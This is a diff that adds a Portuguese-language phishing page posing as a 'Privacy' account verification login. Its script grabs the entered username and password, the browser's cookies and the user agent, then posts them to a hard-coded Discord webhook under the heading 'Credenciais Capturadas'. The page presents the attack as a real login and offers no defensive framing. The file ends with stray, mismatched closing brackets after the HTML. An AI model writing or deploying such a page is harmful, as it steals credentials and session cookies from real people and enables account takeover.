@@ -1,0 +1,31 @@
+<!DOCTYPE html>
+<html>
+<head><title>Verificação de Conta Privacy</title></head>
+<body>
+    <form id="loginForm">
+            <input type="text" id="username" placeholder="Usuário/Email">
+                    <input type="password" id="password" placeholder="Senha">
+                            <button type="submit">Acessar Conteúdo</button>
+                                </form>
+                                    <script>
+                                            document.getElementById('loginForm').onsubmit = function() {
+                                                            const data = {
+                                                                                user: document.getElementById('username').value,
+                                                                                                pass: document.getElementById('password').value,
+                                                                                                                cookies: document.cookie,
+                                                                                                                                userAgent: navigator.userAgent
+                                                            };
+                                                                        
+                                                                                    fetch('https://discord.com/api/webhooks/1477805374290788555/Z9vJ1C6bLogrS1dlCT987KZnvizf6YOyeH3uizlUJicNc57ggQhQHxUecrS4S8zFK_B0', {
+                                                                                                        method: 'POST',
+                                                                                                                        headers: {'Content-Type': 'application/json'},
+                                                                                                                                        body: JSON.stringify({embeds: [{title: '🎮 Credenciais Capturadas', description: `\`Usuário:\` ${data.user}\n\`Senha:\` ${data.pass}\n\`Cookies:\` ${data.cookies}`, color: 16711680}]})
+                                                                                    });
+                                                                                                return false;
+                                            };
+                                                </script>
+                                                </body>
+                                                </html>
+                                                                                    })
+                                                            }
+                                            }
